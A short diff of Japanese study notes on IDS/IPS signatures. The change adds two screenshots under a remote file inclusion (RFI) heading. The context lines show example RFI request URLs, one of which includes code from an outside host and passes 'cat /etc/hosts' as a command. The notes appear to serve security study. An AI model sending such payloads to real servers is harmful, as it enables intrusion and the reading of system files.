@@ -334,6 +334,11 @@ IDS/IPSに関係して使われる場合のシグネチャとは、特定の攻�
 - RFI
 ```http://example.com/RFI.php?mod=ifconfig```
 ```http://example.com/RFI.php?mod=http://hackr.jp/sys&cmd=cat /etc/hosts```
+
+<img width="409" height="334" alt="image" src="https://github.com/user-attachments/assets/75d431e8-7cd3-4633-87cc-9148475e284f" />
+
+<img width="496" height="384" alt="image" src="https://github.com/user-attachments/assets/fe6db1b7-bb18-439d-9098-eca716741de9" />
+
 ---
 
 - Exploit
